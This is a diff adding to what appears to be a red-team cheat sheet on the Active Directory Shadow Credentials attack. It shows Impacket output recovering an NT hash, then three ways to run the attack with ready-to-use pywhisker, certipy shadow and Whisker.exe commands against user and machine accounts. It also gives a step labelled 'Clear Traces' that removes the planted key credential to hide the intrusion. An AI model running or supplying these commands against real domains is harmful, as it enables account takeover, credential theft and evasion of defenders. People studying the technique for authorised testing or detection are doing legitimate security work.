@@ -222,4 +222,19 @@ Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies
 [*] Requesting ticket to self with PAC
 Recovered NT Hash
 a091c1832bcdd4677c28b5a6a1295584
+
+Clear Traces:
+python3 pywhisker.py -d corp.local -u attacker -p 'Password123' --target victim \
+  --action remove --device-id <刚才的DeviceID>
+```
+Second Way:
+```
+certipy shadow auto -u attacker@corp.local -p 'Password123' -dc-ip 10.10.10.1 -account victim
+certipy shadow auto -u attacker@corp.local -p 'Password123' -dc-ip 10.10.10.1 -account 'WS01$' (for machine account)
+```
+Third Way on windows:
+```
+.\Whisker.exe list /target:victim /domain:corp.local /dc:dc01.corp.local
+.\Whisker.exe add /target:victim /domain:corp.local /dc:dc01.corp.local /path:cert.pfx /password:Passw0rd1
+.\Whisker.exe remove /target:victim /domain:corp.local /dc:dc01.corp.local /deviceid:<ID>
 ```
